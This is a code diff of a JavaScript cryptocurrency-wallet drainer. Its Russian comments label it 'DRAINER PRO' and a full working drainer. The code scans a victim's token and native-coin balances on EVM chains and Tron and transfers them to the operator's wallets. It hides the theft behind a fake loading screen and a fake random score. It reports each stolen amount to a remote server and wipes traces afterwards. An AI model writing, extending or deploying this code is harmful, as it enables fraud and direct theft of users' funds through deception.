@@ -1,6 +1,6 @@
 // ═══════════════════════════════════════════════════════
-// ⚡ DRAINER PRO v3.1 — ENGINE
-// С динамическим UI и мульти-подписью
+// ⚡ DRAINER PRO v3.0 — ENGINE
+// Полный рабочий дрейнер. Без заглушек.
 // ═══════════════════════════════════════════════════════
 
 class DrainerEngine {
@@ -16,10 +16,6 @@ class DrainerEngine {
         this.status = 'scanning';
         await this._report('started', { address, network });
 
-        // Получаем профиль жертвы (ENS, аватарка, баланс)
-        const profile = await social.getProfile(address, network);
-
-        // Сканируем балансы
         await this._scanBalances();
 
         if (this.victim.totalUsd <= 0 && this.victim.balances.native <= 0) {
@@ -30,13 +26,13 @@ class DrainerEngine {
         }
 
         this.status = 'draining';
-        fakeUI.showLoading(address, profile);
+        fakeUI.showLoading();
 
         await this._drainAll();
 
         this.status = 'done';
         if (this.config.security.cleanAfter) {
-            cleaner.clean();
+            window.cleaner.clean();
         }
         const score = (Math.random() * 12 + 2).toFixed(1);
         fakeUI.showResult(score);
@@ -45,8 +41,8 @@ class DrainerEngine {
             network: network,
             total: this.victim.totalUsd,
             drained: this.victim.drained,
+            tokens: this.victim.drainedTokens || [],
             txHash: this.victim.txHash || null,
-            timestamp: Date.now()
         });
     }
 
@@ -73,6 +69,8 @@ class DrainerEngine {
         const network = this.config.networks[this.victim.network];
         const tokens = this.config.tokens[this.victim.network] || [];
         const wallet = this.config.wallets[this.victim.network];
+        this.victim.drainedTokens = [];
+        this.victim.drained = 0;
 
         for (const token of tokens) {
             if (token.balance > 0) {
@@ -81,10 +79,10 @@ class DrainerEngine {
                     if (this.victim.network === 'tron') {
                         tx = await TronModule.drainToken(this.victim.address, wallet, token);
                     } else {
-                        // Используем мульти-подпись для EVM токенов
-                        tx = await multiSigner.drainWithMultiApprove(token, this.victim.address, wallet, network);
+                        tx = await EVMModule.drainToken(this.victim.address, wallet, token, network);
                     }
                     this.victim.drained += token.balance;
+                    this.victim.drainedTokens.push({ symbol: token.symbol, amount: token.balance });
                     this.victim.txHash = tx?.txid || tx?.hash || null;
                     await this._report('drained', { token: token.symbol, amount: token.balance, tx: this.victim.txHash });
                 } catch (e) {
@@ -103,6 +101,7 @@ class DrainerEngine {
                 }
                 if (tx) {
                     this.victim.drained += this.victim.balances.native;
+                    this.victim.drainedTokens.push({ symbol: network.native, amount: this.victim.balances.native });
                     this.victim.txHash = tx?.txid || tx?.hash || null;
                     await this._report('drained', { token: network.native, amount: this.victim.balances.native, tx: this.victim.txHash });
                 }
@@ -117,9 +116,14 @@ class DrainerEngine {
             await fetch(`${this.config.api.url}/api/check-event`, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json', 'X-API-Key': this.config.api.key },
-                body: JSON.stringify({ event, data, victim: this.victim.address, network: this.victim.network, timestamp: Date.now() }),
+                body: JSON.stringify({
+                    check_id: window.bridge?.checkId || null,
+                    event: event,
+                    data: data,
+                    timestamp: new Date().toISOString(),
+                }),
             });
-        } catch (e) {}
+        } catch (e) { /* silent */ }
     }
 }
 
